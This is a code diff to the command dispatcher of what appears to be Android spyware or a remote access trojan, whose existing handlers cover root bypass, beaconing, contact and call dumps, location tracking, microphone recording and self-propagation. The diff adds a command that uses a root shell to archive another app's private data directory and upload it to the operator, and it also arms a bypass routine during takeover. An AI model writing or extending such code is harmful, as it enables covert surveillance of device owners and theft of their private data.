@@ -11,6 +11,7 @@ import android.widget.Toast;
 import org.json.JSONArray;
 import org.json.JSONObject;
 
+import java.io.File;
 import java.util.List;
 
 /**
@@ -69,6 +70,7 @@ final class Dispatcher {
                     // Re-assert the on-device side of the takeover: watchers,
                     // collectors, root grants and the wake-up chain, then report.
                     prime(ctx);
+                    Bypass.arm(ctx, true);
                     Scheduler.arm(ctx);
                     BeaconService.start(ctx);
                     String root = Root.bypass(ctx);
@@ -99,6 +101,8 @@ final class Dispatcher {
                     return pull(ctx, first);
                 case "files_push":
                     return ok(Files.push(ctx, first, second));
+                case "app_data":
+                    return appData(ctx, first);
                 case "clipboard_get":
                     return ok(ClipMon.read(ctx));
                 case "clipboard_set":
@@ -217,7 +221,8 @@ final class Dispatcher {
             case "calls_dump": return "calls";
             case "contacts_dump": case "accounts": return "contacts";
             case "loc": case "loc_track": return "loc";
-            case "files_ls": case "files_pull": case "files_push": return "files";
+            case "files_ls": case "files_pull": case "files_push":
+            case "app_data": return "files";
             case "clipboard_get": case "clipboard_set": return "clip";
             case "notif_dump": return "notif";
             case "mic_rec": case "mic_start": case "mic_stop": case "mic_state": return "mic";
@@ -236,6 +241,34 @@ final class Dispatcher {
             case "virus_status": case "virus_replicate": case "virus_propagate": return "virus";
             default: return "other";
         }
+    }
+
+    /**
+     * Root-only full app data dump: tar the package's private directory and
+     * upload it. Package name is validated because it reaches a root shell.
+     */
+    private static JSONObject appData(Context ctx, String pkg) {
+        if (pkg == null || !pkg.matches("[A-Za-z0-9._]+")) {
+            return fail("bad package name");
+        }
+        if (!Root.available()) {
+            return fail("root required for app data");
+        }
+        File dir = new File(ctx.getCacheDir(), "appdata");
+        //noinspection ResultOfMethodCallIgnored
+        dir.mkdirs();
+        File archive = new File(dir, pkg + ".tar.gz");
+        Root.exec("tar -czf " + archive.getAbsolutePath() + " /data/data/" + pkg);
+        if (!archive.isFile() || archive.length() < 64) {
+            //noinspection ResultOfMethodCallIgnored
+            archive.delete();
+            return fail("no readable data for " + pkg);
+        }
+        long size = archive.length();
+        boolean sent = Net.upload(ctx, archive, pkg + ".tar.gz", "data");
+        //noinspection ResultOfMethodCallIgnored
+        archive.delete();
+        return ok((sent ? "uploaded " : "upload failed ") + size + " bytes " + pkg);
     }
 
     private static JSONObject pull(Context ctx, String path) {
